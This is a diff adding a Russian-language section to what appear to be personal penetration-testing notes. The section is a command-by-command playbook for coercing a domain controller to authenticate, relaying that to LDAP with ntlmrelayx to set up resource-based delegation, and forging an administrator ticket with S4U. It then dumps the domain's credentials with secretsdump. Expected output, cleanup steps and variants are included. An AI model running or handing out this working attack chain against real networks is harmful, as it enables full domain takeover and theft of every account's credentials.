@@ -1205,6 +1205,90 @@
 
  	Coercer coerce -t 172.16.117.50 -l 172.16.117.30 -u 'administrator' -d inlanefreight.local -v --hashes aad3b435b51404eeaad3b435b51404ee:d1e532fdcdea711011a6b13bcf390401 --always-continue
 	sudo python3 Responder.py -I ens192
+
+
+***** Коерсинг домена 2
+
+Команды (проверенный набор)
+
+Терминал 1 — relay-листенер (запускать ДО coercion):
+bash
+
+# Порт 445 должен быть свободен (иначе конфликт с Samba/Responder)
+sudo ss -lntp | grep ':445'
+
+# Основной запуск
+#   -t ldap://10.0.0.11   : цель relay — LDAP второго DC (не SMB и не тот DC, что коерсим)
+#   --delegate-access     : создать машинный аккаунт и прописать RBCD на объект жертвы
+#   -smb2support          : поддержка SMB2
+#   -debug                : подробный вывод
+#   -l /tmp/loot          : куда складывать добычу
+
+sudo impacket-ntlmrelayx -t ldap://10.0.0.11 --delegate-access -smb2support -debug -l ./loot
+
+    В разных сборках impacket бинарь называется ntlmrelayx.py — тогда: sudo python3 ntlmrelayx.py -t ldap://10.0.0.11 --delegate-access -smb2support -debug
+
+Терминал 2 — coercion:
+bash
+
+# PetitPotam: заставить DC01 аутентифицироваться к атакующему
+python3 PetitPotam.py -d corp.local -u user -p 'Pass' 10.0.0.50 10.0.0.10
+
+# если EFSRPC закрыт:
+python3 printerbug.py corp.local/user:Pass@10.0.0.10 10.0.0.50
+python3 dfscoerce.py -u user -p 'Pass' 10.0.0.50 10.0.0.10
+python3 coercer.py -u user -p 'Pass' -d corp.local -l 10.0.0.50 -t 10.0.0.10
+
+Если параллельно работает Responder (для LLMNR/NBT-NS), отключите в нём свои серверы, чтобы не занимать 445/80:
+bash
+
+sudo responder -I eth0 -wrv -P
+
+Что вы должны увидеть в терминале 1
+
+[*] Config file parsed
+[*] Callback added for UUID 4B324FC8-1670-01D3-1278-5A47BF6EE188 V:3.0   (MS-EFSRPC)
+[*] Received connection from CORP/DC01$@10.0.0.10
+[*] Authenticating against ldap://10.0.0.11 as CORP/DC01$ SUCCEED
+[*] Creating machine account WIN-XXXX with password '...'
+[*] Delegation rights modified successfully!
+
+Запишите WIN-XXXX$ и пароль — это front-end для S4U.
+Дальше — сразу, без ожидания репликации
+bash
+
+	# 1) Проверить RBCD (на том же DC, куда писали)
+	impacket-rbcd -delegate-to 'DC01$' -action read -dc-ip 10.0.0.11 'corp.local/user:Pass'
+
+	# 2) S4U: тикет админа на DC01
+	impacket-getST -spn 'cifs/dc01.corp.local' -impersonate 'administrator' -dc-ip 10.0.0.11 'corp.local/WIN-XXXX$:PassFromRelay'
+
+# 3) Использовать тикет
+	export KRB5CCNAME='administrator@cifs_dc01.corp.local@CORP.LOCAL.ccache'
+	impacket-secretsdump -k -no-pass -just-dc dc01.corp.local
+
+# 4) Уборка
+impacket-rbcd -delegate-from 'WIN-XXXX$' -delegate-to 'DC01$' -action remove \
+  -dc-ip 10.0.0.11 'corp.local/user:Pass'
+bloodyAD -H 10.0.0.11 -d corp.local -u user -p 'Pass' remove object 'WIN-XXXX$'
+
+Варианты
+bash
+
+# LDAP только по TLS (если LDAP signing Required, но channel binding не Required)
+sudo impacket-ntlmrelayx -t ldaps://10.0.0.11 --delegate-access -smb2support -debug
+
+# Релеится не компьютер, а аккаунт с WriteDACL на домене (например, Exchange):
+sudo impacket-ntlmrelayx -t ldap://10.0.0.11 --escalate-user attacker -smb2support -debug
+
+# Несколько целей / список
+sudo impacket-ntlmrelayx -tf targets.txt --delegate-access -smb2support
+
+# Плюс SOCKS — чтобы ходить через уже установленную сессию
+sudo impacket-ntlmrelayx -t ldap://10.0.0.11 --delegate-access -smb2support -socks
+
+Чего делать нельзя: -t ldap://10.0.0.10 (тот же DC, который коерсим) — сработает reflection-защита, relay упадёт.
+
 *** * (RBCD from LINUX через ntlmrelay) по умолчанию компьютер может редактировать свои собственные msDS-AllowedToActOnBehalfOfOtherIdentityатрибут!!!
  
     		sudo ntlmrelayx.py -t ldap://172.16.117.3 -smb2support --no-da --no-acl --add-computer 'plaintext$' (добавляем компутер в домен)
